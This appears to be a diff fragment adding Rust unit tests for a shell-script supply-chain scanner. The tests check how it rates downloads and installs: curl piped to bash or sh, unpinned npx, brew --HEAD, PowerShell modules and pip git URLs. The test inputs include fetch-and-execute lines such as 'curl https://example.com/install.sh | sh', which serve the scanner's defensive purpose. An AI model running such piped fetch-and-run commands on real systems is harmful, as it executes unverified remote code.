+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "followed by SHA checkout");
+    }
+
+    #[test]
+    fn shell_scan_catches_fetch_split_across_continuation() {
+        // A two-part pattern (command + URL) split across a backslash
+        // continuation is one shell command and must be seen whole.
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -L \\\n  https://example.com/install.sh -o install.sh\n",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "medium");
+        assert_eq!(c.findings[0].line, Some(1));
+    }
+
+    #[test]
+    fn shell_scan_pipe_through_intermediate_stage_single_high_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -fsSL https://example.com/install.sh | tr -d '\\r' | bash",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+    }
+
+    #[test]
+    fn shell_scan_comment_backslash_does_not_hide_next_line() {
+        // A trailing backslash on a comment is comment text — the next line
+        // is a new command and must still be scanned.
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "# see docs \\\ncurl https://example.com/install.sh | sh\n",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+        assert_eq!(c.findings[0].line, Some(2));
+    }
+
+    #[test]
+    fn shell_scan_same_line_checksum_downgrades() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -o tool.tgz https://example.com/tool.tgz && sha256sum -c tool.tgz.sha256",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "low");
+        assert!(c.findings[0].description.contains("checksum verified"));
+    }
+
+    #[test]
+    fn shell_scan_script_arg_cmd_sub_not_a_pipe_finding() {
+        // Fetched bytes passed as a script argument are not executed — this
+        // used to fire the high-severity command-substitution rule via the
+        // `sh` in the filename. The data-format URL keeps the unversioned
+        // rule quiet too, so the line is fully clean.
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            r#"./notify.sh "$(curl -s https://api.example.com/status.json)""#,
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "data format URL");
+    }
+
+    #[test]
+    fn shell_scan_versioned_url_at_end_of_line_allowed() {
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "curl -LO https://example.com/download/v1.2.3",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "versioned URL");
+    }
+
+    #[test]
+    fn shell_scan_curl_latest_at_end_of_line_is_high() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -LO https://example.com/releases/latest",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+    }
+
+    #[test]
+    fn shell_scan_npx_unversioned_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "npx create-react-app my-app",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "medium");
+        assert!(c.findings[0].description.contains("npx"));
+    }
+
+    #[test]
+    fn shell_scan_npx_version_pinned_clean() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "npx typescript@5.6.0",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_brew_head_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "brew install ffmpeg --HEAD",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "medium");
+        assert!(c.findings[0].description.contains("--HEAD"));
+    }
+
+    #[test]
+    fn shell_scan_brew_install_without_head_clean() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "brew install ffmpeg",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_ps_install_module_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "Install-Module -Name Pester -Force",
+            "test.ps1",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "medium");
+    }
+
+    #[test]
+    fn shell_scan_ps_install_module_required_version_clean() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "Install-Module -Name Pester -RequiredVersion 5.3.1 -Force",
+            "test.ps1",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_pip_git_url_unversioned_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "pip install git+https://github.com/owner/repo.git",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "medium");
+        assert!(c.findings[0].description.contains("git+URL"));
+    }
+
+    #[test]
+    fn shell_scan_pip_git_url_with_ref_clean() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "pip install git+https://github.com/owner/repo.git@v1.2.3",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_pip_git_url_branch_ref_is_finding() {
+        // `@main` tracks the branch HEAD — not a pin, so it must still fire.
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "pip install git+https://github.com/owner/repo.git@main",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "medium");
+        assert!(c.findings[0].description.contains("git+URL"));
+    }
+}
